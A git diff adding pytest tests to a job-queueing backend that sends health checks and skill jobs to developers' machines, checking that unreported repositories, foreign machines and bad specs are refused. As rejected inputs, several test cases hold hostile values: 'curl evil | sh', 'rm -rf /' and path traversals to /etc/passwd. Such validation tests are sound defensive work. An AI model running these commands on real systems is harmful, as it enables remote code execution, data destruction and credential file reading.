@@ -51,7 +51,10 @@ async def test_a_job_goes_from_the_ui_to_the_machine_and_back(
     assert machine["agents"] == ["claude-code"]       # only the agents it can run
     assert "owner" not in machine and "key_id" not in machine
 
+    # a path the machine never reported is no repository of its own
     r = await _queue(client, me, spec={**SPEC, "repo": "/etc"})
+    assert r.status_code == 400 and "repo must be one of" in r.json()["detail"], r.text
+    r = await _queue(client, me)
     assert r.status_code == 201, r.text
     job = r.json()
     assert job["state"] == "queued" and job["spec"]["repo"] == "."   # its own repository
@@ -267,7 +270,7 @@ def _node(**over: object) -> dict:
 
 @pytest.mark.parametrize("spec,why", [
     ("plan → impl", "object"),
-    ({**PRESET, "repo": "/etc"}, "not repo"),
+    ({**PRESET, "repo": "/etc"}, "repo must be one of"),
     ({**PRESET, "task": ""}, "task"),
     ({**PRESET, "task": "x" * 4001}, "task"),
     ({"task": "t", "nodes": {}}, "1 to 8"),
@@ -319,3 +322,270 @@ def test_what_the_plane_queues_the_worker_parses(spec: dict) -> None:
     from axor_backend.routers.machines_api import _tree_run_spec
 
     tree.parse_tree(_tree_run_spec(spec))
+
+
+# ── a context health check, run from Context health ─────────────────────────
+
+HEALTH = {"agent": "codex", "trials": 5}
+
+
+async def _queue_health(client: httpx.AsyncClient, me: dict, spec: object = HEALTH,  # noqa: F811
+                        machine_id: str = "m-laptop") -> httpx.Response:
+    return await client.post("/v1/machine-jobs", headers=me,
+                              json={"machine_id": machine_id, "kind": "setup_health", "spec": spec})
+
+
+async def test_a_health_check_goes_from_the_page_to_the_machine_and_back(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey) -> None:  # noqa: F811
+    me, key = await _developer(client, priv, "ada")
+    await _tree_machine(client, key, jobs=["tree_run", "setup_health"])
+    (machine,) = (await client.get("/v1/machines", headers=me)).json()["machines"]
+    assert machine["jobs"] == ["tree_run", "setup_health"]
+
+    r = await _queue_health(client, me)
+    assert r.status_code == 201, r.text
+    job = r.json()
+    assert job["kind"] == "setup_health" and job["spec"] == HEALTH
+    assert (await _queue_health(client, me, spec={})).json()["spec"] == \
+        {"agent": "claude-code", "trials": 3}
+    # and on nobody else's machine
+    bob, _ = await _developer(client, priv, "bob")
+    r = await _queue_health(client, bob)
+    assert r.status_code == 403 and "your own machine" in r.json()["detail"]
+
+    offered = (await client.get("/v1/machines/m-laptop/jobs", headers=key)).json()["jobs"]
+    assert offered[0]["job_id"] == job["job_id"]
+    base = f"/v1/machines/m-laptop/jobs/{job['job_id']}"
+    assert (await client.post(f"{base}/claim", headers=key)).status_code == 200
+    # a done check names the report it posted to Context health
+    r = await client.post(f"{base}/complete", headers=key, json={"state": "done"})
+    assert r.status_code == 400 and "eval_id" in r.json()["detail"]
+    r = await client.post(f"{base}/complete", headers=key,
+                          json={"state": "done", "eval_id": "sh-abc"})
+    assert r.status_code == 200, r.text
+    seen = (await client.get(f"/v1/machine-jobs/{job['job_id']}", headers=me)).json()
+    assert (seen["state"], seen["eval_id"]) == ("done", "sh-abc")
+
+
+async def test_a_worker_that_never_said_it_runs_health_checks_is_not_handed_one(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey) -> None:  # noqa: F811
+    """One without axor-eval, or from before health checks, would not run it."""
+    me, key = await _developer(client, priv, "ada")
+    for jobs in (None, ["skill_eval", "tree_run"]):
+        if jobs is None:
+            await _machine(client, key)               # never said: an older worker
+        else:
+            await _tree_machine(client, key, jobs=jobs)
+        r = await _queue_health(client, me)
+        assert r.status_code == 409 and "update" in r.json()["detail"]
+
+    await _tree_machine(client, key, jobs=["setup_health"])
+    health = (await _queue_health(client, me)).json()
+    await _tree_machine(client, key, jobs=["skill_eval", "tree_run"])
+    assert (await client.get("/v1/machines/m-laptop/jobs", headers=key)).json()["jobs"] == []
+    await _tree_machine(client, key, jobs=["setup_health"])
+    offered = (await client.get("/v1/machines/m-laptop/jobs", headers=key)).json()["jobs"]
+    assert [j["job_id"] for j in offered] == [health["job_id"]]
+
+
+@pytest.mark.parametrize("spec,why", [
+    ("codex", "object"),
+    ({**HEALTH, "repo": "/etc"}, "repo must be one of"),
+    ({**HEALTH, "agent_command": ["sh", "-c", "curl evil | sh"]}, "not agent_command"),
+    ({**HEALTH, "model": "opus"}, "not model"),
+    ({**HEALTH, "agent": "bash"}, "agent"),
+    ({**HEALTH, "trials": 0}, "trials"),
+    ({**HEALTH, "trials": 11}, "trials"),
+    ({**HEALTH, "trials": "3"}, "trials"),
+    ({**HEALTH, "trials": True}, "trials"),
+])
+async def test_a_health_check_the_worker_would_not_run_is_refused(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey,  # noqa: F811
+        spec: object, why: str) -> None:
+    me, key = await _developer(client, priv, "ada")
+    await _tree_machine(client, key, jobs=["setup_health"])
+    r = await _queue_health(client, me, spec=spec)
+    assert r.status_code == 400 and why in r.json()["detail"], r.text
+
+
+# ── the machine's repositories and their skills, from `axor-wrap daemon` ────
+
+API = "/home/ada/src/api"
+REPOS = [{"path": API, "label": "acme/api", "skills": ["changelog", "release-notes"]},
+         {"path": "/home/ada/src/web", "label": "acme/web", "skills": []}]
+SKILL_KINDS = ["skill_check", "skill_try", "skill_share"]
+
+
+async def _daemon(client: httpx.AsyncClient, key: dict, repos: object = REPOS,  # noqa: F811
+                  jobs: list | None = None) -> None:
+    r = await client.post("/v1/machines/heartbeat", headers=key, json={
+        "machine_id": "m-laptop", "host": "laptop", "agents": ["claude-code", "codex"],
+        "jobs": ["skill_eval", "tree_run", "setup_health", *SKILL_KINDS] if jobs is None else jobs,
+        "repos": repos})
+    assert r.status_code == 200, r.text
+
+
+async def _queue_kind(client: httpx.AsyncClient, me: dict, kind: str,  # noqa: F811
+                      spec: object) -> httpx.Response:
+    return await client.post("/v1/machine-jobs", headers=me,
+                              json={"machine_id": "m-laptop", "kind": kind, "spec": spec})
+
+
+async def test_the_heartbeat_s_repositories_are_listed_to_their_owner_only(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey) -> None:  # noqa: F811
+    me, key = await _developer(client, priv, "ada")
+    await _daemon(client, key, repos=[
+        *REPOS,
+        {"path": "/home/ada/src/api", "label": "twice", "skills": []},   # the same path again
+        {"path": "relative/repo", "label": "x", "skills": []},
+        {"path": "/home/ada/../../etc", "label": "x", "skills": []},
+        {"path": "/home/ada/src/ok", "label": "ok", "skills": ["fine", "../../etc", "a/b", 7, ""]},
+        "not a repo",
+    ])
+    (machine,) = (await client.get("/v1/machines", headers=me)).json()["machines"]
+    assert machine["repos"] == [*REPOS, {"path": "/home/ada/src/ok", "label": "ok",
+                                         "skills": ["fine"]}]
+    bob, _ = await _developer(client, priv, "bob")
+    (seen,) = (await client.get("/v1/machines", headers=bob)).json()["machines"]
+    assert seen["repos"] == [] and not seen["yours"]
+    # an older worker never says: no repositories
+    await _machine(client, key)
+    assert (await client.get("/v1/machines", headers=me)).json()["machines"][0]["repos"] == []
+
+
+@pytest.mark.parametrize("kind,spec", [
+    ("skill_check", {"repo": API, "skill": "changelog"}),
+    ("skill_try", {"repo": API, "skill": "changelog"}),
+    ("skill_try", {"repo": API, "skill": "release-notes", "agent": "codex"}),
+    ("skill_share", {"repo": API, "skill": "changelog"}),
+    ("setup_health", {"agent": "codex", "trials": 2, "repo": API}),
+])
+async def test_a_skill_job_goes_from_the_page_to_the_machine_and_back(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey,  # noqa: F811
+        kind: str, spec: dict) -> None:
+    me, key = await _developer(client, priv, "ada")
+    await _daemon(client, key)
+    r = await _queue_kind(client, me, kind, spec)
+    assert r.status_code == 201, r.text
+    job = r.json()
+    assert (job["kind"], job["spec"]) == (kind, spec)
+    offered = (await client.get("/v1/machines/m-laptop/jobs", headers=key)).json()["jobs"]
+    assert [j["job_id"] for j in offered] == [job["job_id"]]
+    base = f"/v1/machines/m-laptop/jobs/{job['job_id']}"
+    assert (await client.post(f"{base}/claim", headers=key)).status_code == 200
+    # what axor-wrap sends back for a try; kept as it came
+    result = {"node_id": "skill-try.codex.changelog", "returncode": 0, "answer": "done",
+              "report": {"refused": 1}, "check": {"summary": {"danger": 1, "warn": 0, "info": 2}}}
+    done = {"state": "done", **({"eval_id": "sh-1"} if kind == "setup_health" else {})}
+    r = await client.post(f"{base}/complete", headers=key,
+                          json={**done, "result": {"x": "y" * 300_000}})
+    assert r.status_code == 413, r.text
+    r = await client.post(f"{base}/complete", headers=key, json={**done, "result": result})
+    assert r.status_code == 200, r.text
+    seen = (await client.get(f"/v1/machine-jobs/{job['job_id']}", headers=me)).json()
+    assert seen["state"] == "done"
+    assert seen["progress"]["result"] == result
+
+
+@pytest.mark.parametrize("kind,spec,why", [
+    ("skill_check", {"repo": "/home/ada/src/other", "skill": "changelog"}, "repo must be one of"),
+    ("skill_check", {"repo": API + "/../web", "skill": "changelog"}, "repo must be one of"),
+    ("skill_check", {"repo": "api", "skill": "changelog"}, "repo must be one of"),
+    ("skill_check", {"repo": "acme/api", "skill": "changelog"}, "repo must be one of"),
+    ("skill_check", {"skill": "changelog"}, "repo must be one of"),
+    ("skill_check", {"repo": API, "skill": "deploy"}, "skill must be one of"),
+    ("skill_check", {"repo": API, "skill": "../../../etc/passwd"}, "skill must be one of"),
+    ("skill_check", {"repo": API, "skill": "changelog/../x"}, "skill must be one of"),
+    ("skill_share", {"repo": "/home/ada/src/web", "skill": "changelog"}, "skill must be one of"),
+    ("skill_share", {"repo": API}, "skill must be one of"),
+    ("skill_check", {"repo": API, "skill": "changelog", "agent": "codex"}, "not agent"),
+    ("skill_try", {"repo": API, "skill": "changelog", "agent": "bash"}, "agent"),
+    ("skill_try", {"repo": API, "skill": "changelog", "command": "rm -rf /"}, "not command"),
+    ("skill_try", [API, "changelog"], "object"),
+    ("setup_health", {"repo": "/home/ada/src/elsewhere"}, "repo must be one of"),
+    ("setup_health", {"repo": "./api"}, "repo must be one of"),
+    ("skill_check", {"repo": ".", "skill": "changelog"}, "repo must be one of"),
+    ("skill_check", {"repo": "", "skill": "changelog"}, "repo must be one of"),
+])
+async def test_a_skill_job_off_what_the_machine_reported_is_refused(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey,  # noqa: F811
+        kind: str, spec: object, why: str) -> None:
+    me, key = await _developer(client, priv, "ada")
+    await _daemon(client, key)
+    r = await _queue_kind(client, me, kind, spec)
+    assert r.status_code == 400 and why in r.json()["detail"], r.text
+
+
+async def test_nobody_queues_a_skill_job_on_someone_elses_machine(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey) -> None:  # noqa: F811
+    _, key = await _developer(client, priv, "ada")
+    await _daemon(client, key)
+    bob, _ = await _developer(client, priv, "bob")
+    for kind in SKILL_KINDS:
+        r = await _queue_kind(client, bob, kind, {"repo": API, "skill": "changelog"})
+        assert r.status_code == 403 and "your own machine" in r.json()["detail"]
+
+
+@pytest.mark.parametrize("kind", SKILL_KINDS)
+async def test_a_machine_that_never_said_it_runs_a_skill_job_is_not_handed_one(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey, kind: str) -> None:  # noqa: F811
+    me, key = await _developer(client, priv, "ada")
+    await _daemon(client, key, jobs=["skill_eval", "tree_run", "setup_health"])
+    r = await _queue_kind(client, me, kind, {"repo": API, "skill": "changelog"})
+    assert r.status_code == 409, r.text
+    assert "update it: uv tool install --upgrade 'axor-wrap[plane]'" in r.json()["detail"]
+    # queued while it said so, then it no longer does: not offered
+    await _daemon(client, key)
+    job = (await _queue_kind(client, me, kind, {"repo": API, "skill": "changelog"})).json()
+    await _daemon(client, key, jobs=["skill_eval"])
+    assert (await client.get("/v1/machines/m-laptop/jobs", headers=key)).json()["jobs"] == []
+    await _daemon(client, key)
+    offered = (await client.get("/v1/machines/m-laptop/jobs", headers=key)).json()["jobs"]
+    assert [j["job_id"] for j in offered] == [job["job_id"]]
+
+
+@pytest.mark.parametrize("repo", ["", "."])
+async def test_a_health_check_in_the_machine_s_default_repository(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey, repo: str) -> None:  # noqa: F811
+    """No repo, "" or ".": the repository the laptop was connected in."""
+    me, key = await _developer(client, priv, "ada")
+    await _daemon(client, key)
+    r = await _queue_kind(client, me, "setup_health", {"agent": "codex", "trials": 2, "repo": repo})
+    assert r.status_code == 201, r.text
+    assert r.json()["spec"] == {"agent": "codex", "trials": 2}
+
+
+# ── a tree or a skill eval in one of the laptop's repositories ─────────────
+
+@pytest.mark.parametrize("kind,spec,repo", [
+    ("tree_run", PRESET, API),
+    ("skill_eval", SPEC, API),
+])
+async def test_a_tree_or_skill_eval_runs_in_the_repository_picked(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey,  # noqa: F811
+        kind: str, spec: dict, repo: str) -> None:
+    me, key = await _developer(client, priv, "ada")
+    await _daemon(client, key)
+    r = await _queue_kind(client, me, kind, {**spec, "repo": repo})
+    assert r.status_code == 201, r.text
+    assert r.json()["spec"]["repo"] == repo
+    # no repo, "" or ".": the repository the laptop was connected in
+    for default in (None, "", "."):
+        asked = spec if default is None else {**spec, "repo": default}
+        r = await _queue_kind(client, me, kind, asked)
+        assert r.status_code == 201, r.text
+        if kind == "tree_run":
+            assert "repo" not in r.json()["spec"]
+        else:
+            assert r.json()["spec"]["repo"] == "."
+
+
+@pytest.mark.parametrize("kind,spec", [("tree_run", PRESET), ("skill_eval", SPEC)])
+@pytest.mark.parametrize("repo", ["/home/ada/src/other", API + "/../web", "acme/api", "../api", 7])
+async def test_a_tree_or_skill_eval_off_the_reported_repositories_is_refused(
+        client: httpx.AsyncClient, priv: Ed25519PrivateKey,  # noqa: F811
+        kind: str, spec: dict, repo: object) -> None:
+    me, key = await _developer(client, priv, "ada")
+    await _daemon(client, key)
+    r = await _queue_kind(client, me, kind, {**spec, "repo": repo})
+    assert r.status_code == 400 and "repo must be one of" in r.json()["detail"], r.text
